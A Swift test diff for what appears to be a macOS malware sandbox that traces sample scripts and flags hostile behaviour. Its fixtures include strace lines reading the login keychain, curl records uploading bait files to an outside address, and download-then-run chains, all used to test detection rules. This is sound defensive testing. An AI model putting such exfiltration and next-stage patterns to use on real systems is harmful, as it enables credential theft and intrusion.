@@ -423,10 +423,67 @@ struct ChamberFollowTests {
         }
         var answers = ChamberAnswers()
         let got = follow(f, check: check).fetch(["https://evil.example/tool"], into: &answers)
-        #expect(seen.names == ["tool"])
+        #expect(seen.names == ["download"])  // checked by its content, never by a name the server chose
         #expect(got[0].checkVerdict == .dangerous)
         #expect(got[0].checkSummary?.contains("Downloads code") == true)
         #expect(ChamberFollow.alerts(for: got).map(\.rule) == ["downloads-flagged-file"])
+    }
+
+    @Test func fetchedFilesAreCheckedUnderASafeName() {
+        // A .dmg or .pkg name would make the file check attach or expand it on this Mac.
+        #expect(ChamberFollow.checkName(for: URL(string: "https://evil.example/Update.dmg")!) == "download")
+        #expect(ChamberFollow.checkName(for: URL(string: "https://evil.example/x.pkg")!) == "download")
+        #expect(ChamberFollow.checkName(for: URL(string: "https://evil.example/a")!) == "download")
+        #expect(ChamberFollow.checkName(for: URL(string: "https://evil.example/stage2.sh")!) == "stage2.sh")
+        #expect(ChamberFollow.checkName(for: URL(string: "https://evil.example/s.py")!) == "s.py")
+        #expect(ChamberFollow.NoMounting().mount(URL(fileURLWithPath: "/tmp/x.dmg")) == nil)
+    }
+
+    @Test func everyRedirectIsCheckedBeforeItIsFollowed() {
+        let gate = ChamberFetcher.Gate(resolve: { $0 == "lan.example" ? ["10.0.0.5"] : ["203.0.113.9"] })
+        #expect(gate.refusal(URL(string: "https://cdn.example/x")!) == nil)
+        #expect(gate.refusal(URL(string: "http://127.0.0.1:8080/x")!) != nil)
+        #expect(gate.refusal(URL(string: "http://192.168.1.1/")!) != nil)
+        #expect(gate.refusal(URL(string: "https://lan.example/x")!) != nil)  // by its DNS answer
+        #expect(gate.refusal(URL(string: "ftp://cdn.example/x")!) != nil)
+        // The delegate stops a redirect into the local network instead of following it.
+        let d = ChamberFetcher.Delegate(gate: gate, maxBytes: 100)
+        let task = URLSession.shared.dataTask(with: URL(string: "https://evil.example/a")!)
+        let hop = HTTPURLResponse(url: URL(string: "https://evil.example/a")!, statusCode: 302, httpVersion: nil, headerFields: nil)!
+        let followed = Box()
+        d.urlSession(
+            URLSession.shared, task: task, willPerformHTTPRedirection: hop, newRequest: URLRequest(url: URL(string: "http://192.168.1.1/")!)
+        ) {
+            followed.names.append($0?.url?.absoluteString ?? "stopped")
+        }
+        d.urlSession(
+            URLSession.shared, task: task, willPerformHTTPRedirection: hop,
+            newRequest: URLRequest(url: URL(string: "https://cdn.example/b")!)
+        ) {
+            followed.names.append($0?.url?.absoluteString ?? "stopped")
+        }
+        #expect(followed.names == ["stopped", "https://cdn.example/b"])
+        #expect(d.refused?.contains("private") == true)
+        // More than ten hops is a loop.
+        for _ in 0..<12 {
+            d.urlSession(
+                URLSession.shared, task: task, willPerformHTTPRedirection: hop,
+                newRequest: URLRequest(url: URL(string: "https://cdn.example/b")!)
+            ) { _ in }
+        }
+        #expect(d.refused?.contains("redirects") == true)
+        task.cancel()
+    }
+
+    @Test func aBodyOverTheLimitIsCutOffWhileItArrives() {
+        let d = ChamberFetcher.Delegate(gate: ChamberFetcher.Gate(resolve: { _ in [] }), maxBytes: 10)
+        let task = URLSession.shared.dataTask(with: URL(string: "https://evil.example/big")!)
+        d.urlSession(URLSession.shared, dataTask: task, didReceive: Data(count: 6))
+        #expect(!d.tooBig)
+        d.urlSession(URLSession.shared, dataTask: task, didReceive: Data(count: 6))
+        #expect(d.tooBig)
+        #expect(d.body.count <= 10)
+        task.cancel()
     }
 
     @Test func roundsStopAtTheLimitsAndMergeWhatEachRoundSaw() throws {
@@ -832,5 +889,162 @@ struct ChamberARTMissTests {
         ]
         let parsed = StraceLog.parse(lines.joined(separator: "\n"))
         #expect(parsed.events.first { $0.kind == "exec" }?.target?.path == "/tmp/helper")
+    }
+}
+
+@Suite("Detonation chamber: review fixes")
+struct ChamberReviewFixTests {
+    let judge = ChamberJudge(guestHome: URL(fileURLWithPath: ChamberImage.guestHome))
+
+    func events(_ lines: [String]) -> [ESEvent] {
+        let head = #"365 1795494743.000000 execve("/bin/sh", ["/bin/sh", "./sample.sh"], 0x1 /* 1 var */) = 0"#
+        return StraceLog.parse(([head] + lines).joined(separator: "\n")).events
+    }
+
+    func rules(_ lines: [String], _ requests: [ChamberRequest] = []) -> [String] {
+        judge.judge(events: events(lines), samplePID: 365, requests: requests).alerts.map(\.rule)
+    }
+
+    @Test func guestTextCantDriveTheTerminal() {
+        // A record whose URL or file names carry control characters (ESC sequences, OSC 52) isn't believed.
+        let esc = "\u{1b}"
+        let r = ChamberRequest.parse(
+            "curl\tGET\thttp://a.example/\(esc)[2K\t\t\ncurl\tPOST\thttps://b.example/\t\t\t/tmp/a\(esc)]52;c;x\t/tmp/ok\n")
+        #expect(r.map(\.url) == ["https://b.example/"])
+        #expect(r.first?.uploads == ["/tmp/ok"])
+        #expect(ChamberText.printable("ok\(esc)[3A\u{7}\u{9b}x\ttab") == "ok?[3A??x\ttab")
+    }
+
+    @Test func theAgentCantBeShadowedByThePayload() {
+        let s = ChamberImage.initScript(command: "/bin/sh ./x", seconds: 30)
+        for tool in [
+            "/usr/bin/strace -f", "/usr/bin/timeout -s KILL", "/bin/cat ", "/usr/bin/head ", "/sbin/poweroff -f", "/bin/mount -t proc",
+        ] {
+            #expect(s.contains(tool), "\(tool)")
+        }
+        // /usr/local/bin, where packages put their tools, comes last, after the stand-ins.
+        #expect(s.contains("PATH=/usr/bin:/bin:/usr/sbin:/sbin:/usr/local/bin"))
+    }
+
+    @Test func theSampleCantForgeTheEvidenceSections() {
+        // Everything else is killed before the agent prints, and the last section is the real one.
+        #expect(ChamberImage.initScript(command: "/bin/sh ./x", seconds: 30).contains("/bin/kill -9 -1"))
+        let console = [
+            "==MACX-READY==", "==MACX-TRACE==", "1 1.0 fake", "==MACX-END==", "==MACX-SLEEPS==", "==MACX-SLEEPS-END==",
+            "==MACX-TRACE==", "2 2.0 real", "==MACX-END==", "==MACX-REQUESTS==", "curl\tGET\thttps://x/\t\t", "==MACX-REQUESTS-END==",
+            "==MACX-SLEEPS==", "600", "==MACX-SLEEPS-END==", "==MACX-OUTPUT==", "hi", "==MACX-OUTPUT-END==",
+        ].joined(separator: "\n")
+        let c = ChamberConsole.parse(console)
+        #expect(c.trace == "2 2.0 real")
+        #expect(c.sleeps == "600")
+    }
+
+    @Test func versionChecksAreNotAPipe() {
+        let curl = (366, "/usr/bin/curl", ["curl", "-fsSL", "-o", "x.tgz", "https://example.invalid/x.tgz"])
+        for argv in [["python3", "--version"], ["node", "-v"], ["perl", "-v"], ["bash", "--version"], ["python3", "-V"]] {
+            let lines = [
+                #"365 1795494743.1 clone(child_stack=NULL, flags=SIGCHLD) = 366"#,
+                #"366 1795494743.2 execve("\#(curl.1)", [\#(curl.2.map { "\"\($0)\"" }.joined(separator: ", "))], 0x1 /* 1 var */) = 0"#,
+                #"365 1795494743.3 clone(child_stack=NULL, flags=SIGCHLD) = 367"#,
+                #"367 1795494743.4 execve("/usr/bin/\#(argv[0])", [\#(argv.map { "\"\($0)\"" }.joined(separator: ", "))], 0x1 /* 1 var */) = 0"#,
+            ]
+            #expect(!rules(lines).contains("downloads-next-stage"), "\(argv)")
+        }
+        #expect(NextStage.code(["sh"]) == .stdin)
+        #expect(NextStage.code(["bash", "-x"]) == .stdin)
+        #expect(NextStage.code(["python3", "-"]) == .stdin)
+        #expect(NextStage.code(["python3", "--version"]) == .none)
+    }
+
+    @Test func cdIsFollowed() {
+        #expect(StraceLog.traceSyscalls.contains("chdir"))
+        #expect(StraceLog.traceSyscalls.contains("fchdir"))
+        let e = events([
+            #"365 1795494743.1 openat(AT_FDCWD</Users/chamber/Downloads>, "a", O_RDONLY) = 3</Users/chamber/Downloads/a>"#,
+            #"365 1795494743.2 chdir("/tmp")   = 0"#,  // strace pads short calls to line up the result
+            #"365 1795494743.3 clone(child_stack=NULL, flags=SIGCHLD) = 366"#,
+            #"366 1795494743.4 execve("./p", ["./p"], 0x1 /* 1 var */) = 0"#,
+            #"365 1795494743.5 fchdir(4</Users/chamber/Library>)  = 0"#,
+            #"365 1795494743.6 openat(AT_FDCWD, "Keychains/login.keychain-db", O_RDONLY) = -1 EACCES (Permission denied)"#,
+        ])
+        #expect(e.first { $0.kind == "exec" && $0.target?.pid == 366 }?.target?.path == "/tmp/p")
+        let saved = [ChamberRequest(tool: "curl", method: "GET", url: "https://x/p", output: "/tmp/p")]
+        #expect(judge.judge(events: e, samplePID: 365, requests: saved).alerts.contains { $0.rule == "downloads-next-stage" })
+    }
+
+    @Test func aLinkToBaitIsReadAsTheBait() {
+        // -y names the file the handle really points at.
+        let r = rules([
+            #"365 1795494743.1 openat(AT_FDCWD</tmp>, "/tmp/x", O_RDONLY|O_LARGEFILE) = 3</Users/chamber/Library/Keychains/login.keychain-db>"#
+        ])
+        #expect(r.contains("reads-keychain"))
+    }
+
+    @Test func oddNamesDontConfuseTheResult() {
+        // A folder named like a failed call, inside a -y annotation (strace escapes < and > there, not parentheses).
+        let p = StraceLog.parse(#"365 1.5 openat(5</tmp/x) = -1 E>, "login.keychain-db", O_RDONLY) = 3</tmp/x) = -1 E/login.keychain-db>"#)
+        #expect(p.events.first?.filePath == "/tmp/x) = -1 E/login.keychain-db")
+        #expect(p.skipped == 0)
+    }
+
+    @Test func onlyInstallersScriptsFolderIsExempt() {
+        let scripts = rules([
+            #"365 1795494743.1 execve("/private/tmp/PKInstallSandbox.macx/Scripts/x/helper", ["./helper"], 0x1 /* 1 var */) = 0"#
+        ])
+        #expect(!scripts.contains("exec-from-hidden-or-temp"))
+        let dropped = rules([#"365 1795494743.1 execve("/private/tmp/PKInstallSandbox.macx/payload", ["./payload"], 0x1 /* 1 var */) = 0"#])
+        #expect(dropped.contains("exec-from-hidden-or-temp"))
+    }
+
+    @Test func aFloodOfRequestsCantHideTheUpload() {
+        var lines = (0..<900).map { "curl\tGET\thttps://junk.example/\($0 % 3)\t\t" }
+        lines.append("curl\tPOST\thttps://203.0.113.9/up\t\tbait\t/tmp/out.zip")
+        let r = ChamberRequest.parse(lines.joined(separator: "\n"))
+        #expect(r.contains { $0.carries == ["bait"] })
+        #expect(r.count == 4)  // repeats are one request
+        // Over the cap, the plain ones give way.
+        let many = (0..<600).map { "curl\tGET\thttps://junk.example/\($0)\t\t" } + ["curl\tPOST\thttps://203.0.113.9/up\t\t\t/tmp/k"]
+        let capped = ChamberRequest.parse(many.joined(separator: "\n"))
+        #expect(capped.count == ChamberRequest.maxLines)
+        #expect(capped.last?.uploads == ["/tmp/k"])
+        #expect(ChamberImage.initScript(command: "/bin/sh ./x", seconds: 30).contains("/usr/bin/awk"))
+    }
+
+    @Test func standInFixes() throws {
+        let tmp = try TempDir()
+        let work = tmp.url.appendingPathComponent("work")
+        try FileManager.default.createDirectory(at: work, withIntermediateDirectories: true)
+        // Inline data that carries a bait file's content is marked too.
+        _ = try StandIn.run(
+            "curl", ["-d", "k=\(ChamberImage.baitMarker)-secret", "https://example.invalid/a"], records: tmp.url, cwd: work)
+        // Options with a value aren't web addresses.
+        _ = try StandIn.run(
+            "curl", ["--url-query", "q=1", "--doh-url", "https://doh.example/q", "--hsts", "h.txt", "https://example.invalid/b"],
+            records: tmp.url, cwd: work)
+        _ = try StandIn.run("wget", ["-Y", "on", "https://example.invalid"], records: tmp.url, cwd: work)
+        let r = ChamberRequest.parse(try tmp.read("records/requests"))
+        #expect(r.map(\.url) == ["https://example.invalid/a", "https://example.invalid/b", "https://example.invalid"])
+        #expect(r.first?.carries == ["bait"])
+        #expect(r.last?.output?.hasSuffix("/work/index.html") == true)
+    }
+
+    @Test func bigPackageFilesAreSkippedBeforeTheyAreRead() throws {
+        let tmp = try TempDir()
+        _ = try tmp.file("x/Scripts/postinstall", "#!/bin/sh\necho\n")
+        _ = try tmp.file("x/Scripts/big.bin", String(repeating: "a", count: 2000))
+        let plan = ChamberPackage.plan(expanded: tmp.url.appendingPathComponent("x"), packageName: "P.pkg", maxScriptBytes: 1000) { _ in []
+        }
+        #expect(plan.files.map { ($0.path as NSString).lastPathComponent } == ["postinstall"])
+    }
+
+    @Test func aVeryDeepChainOfForksStillCounts() {
+        var lines: [String] = []
+        var parent = 365
+        for child in 366..<666 {
+            lines.append("\(parent) 1795494743.1 clone(child_stack=NULL, flags=SIGCHLD) = \(child)")
+            parent = child
+        }
+        lines.append(#"\#(parent) 1795494743.2 openat(AT_FDCWD</>, "/Users/chamber/Library/Keychains/login.keychain-db", O_RDONLY) = 3"#)
+        #expect(rules(lines).contains("reads-keychain"))
     }
 }
